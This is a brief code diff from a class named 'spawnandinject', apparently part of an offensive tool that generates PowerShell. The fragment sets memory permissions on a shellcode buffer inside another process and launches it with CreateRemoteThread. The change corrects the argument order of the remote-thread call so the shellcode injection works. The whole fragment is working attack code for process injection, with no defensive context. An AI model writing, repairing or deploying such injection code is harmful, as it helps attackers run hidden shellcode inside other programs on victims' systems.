@@ -40,7 +40,7 @@ class spawnandinject:
     $oldProtect = [uint32]0
     $result = {VirtualProtectEx}($hProcess, $address, $shellcode.Length, $memoryPermission, [ref]$oldProtect)
 
-    $thread = {CreateRemoteThread}($hProcess, 0, [IntPtr]::Zero, $address, [IntPtr]::Zero, 0, [IntPtr]::Zero)
+    $thread = {CreateRemoteThread}($hProcess, [IntPtr]::Zero, 0, $address, [IntPtr]::Zero, 0, [IntPtr]::Zero)
     {WaitForSingleObject}($thread, 500)
     {CloseHandle}($thread)
 
